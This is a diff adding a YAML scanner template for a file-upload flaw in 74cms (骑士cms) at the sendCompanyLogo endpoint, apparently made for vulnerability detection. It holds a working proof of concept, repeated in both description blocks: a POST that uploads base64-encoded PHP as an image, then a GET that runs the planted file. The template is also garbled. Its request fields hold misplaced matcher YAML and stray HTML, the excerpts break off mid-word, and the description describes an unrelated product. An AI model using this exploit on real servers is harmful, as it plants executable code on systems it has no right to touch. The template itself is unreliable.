@@ -1,0 +1,146 @@
+Id:
+VulnIde: 'vuln-Tss-5007'
+Name: '骑士cms-sendCompanyLogo-文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/upload/company_logo/{{path}}.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36
+      extractors: 
+    PostData: |-
+      - type: regex
+      name: path
+      group: 1
+      regex:
+      - 'upload\\/company_logo\\/100\\/(\w*)'
+      internal: true
+      matchers:
+      - type: dsl
+      dsl:
+      - "status_code==200 && contains(body_2, '12321')"
+      %3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】骑士cms-sendCompanyLogo-文件上传
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: 74cms-sendCompanyLogo-upload
+  info:
+   name: 骑士cms-sendCompanyLogo-文件上传
+   author: rain
+   severity: high
+   description: 由于配置上的缺陷，攻击者可以在安美数字酒店宽带系统上执行远程命令，可能导致未经授权的访问和敏感信息泄露。
+   metadata:
+   fofa-query: app="骑士-74CMS"
+  requests:
+   - raw:
+   - |
+   POST /v1_0/company/index/sendCompanyLogo HTTP/1.1
+   Host: {{Hostname}}
+   User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36
+   Content-Type: application/x-www-form-urlencoded
+   Content-Length: 56
+   imgBase64=data:image/php;base64,PD9waHAgZWNobyAxMTEqMTExO3VubGluayhfX0ZJTEVfXyk7Pz4=
+   - |
+   GET /upload/company_logo/{{path}}.php HTTP/1.1
+   Host: {{Hostname}}
+   User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36
+   extractors:
+   - type: regex
+   name: path
+   group: 1
+   regex:
+   - 'upload\\/company_logo\\/100\\/(\w*)'
+   internal: true
+   matchers:
+   - type: dsl
+   dsl:
+   - "status_co
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-6515）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106515
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 骑士cms-sendCompanyLogo-文件上传
+    Description: |
+      【语料描述】骑士cms-sendCompanyLogo-文件上传
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: 74cms-sendCompanyLogo-upload
+      info:
+       name: 骑士cms-sendCompanyLogo-文件上传
+       author: rain
+       severity: high
+       description: 由于配置上的缺陷，攻击者可以在安美数字酒店宽带系统上执行远程命令，可能导致未经授权的访问和敏感信息泄露。
+       metadata:
+       fofa-query: app="骑士-74CMS"
+      requests:
+       - raw:
+       - |
+       POST /v1_0/company/index/sendCompanyLogo HTTP/1.1
+       Host: {{Hostname}}
+       User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36
+       Content-Type: application/x-www-form-urlencoded
+       Content-Length: 56
+       imgBase64=data:image/php;base64,PD9waHAgZWNobyAxMTEqMTExO3VubGluayhfX0ZJTEVfXyk7Pz4=
+       - |
+       GET /upload/company_logo/{{path}}.php HTTP/1.1
+       Host: {{Hostname}}
+       User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36
+       extractors:
+       - type: regex
+       name: path
+       group: 1
+       regex:
+       - 'upload\\/company_logo\\/100\\/(\w*)'
+       internal: true
+       matchers:
+       - type: dsl
+       dsl:
+       - "status_co
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-6515）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-6515)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-6515). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
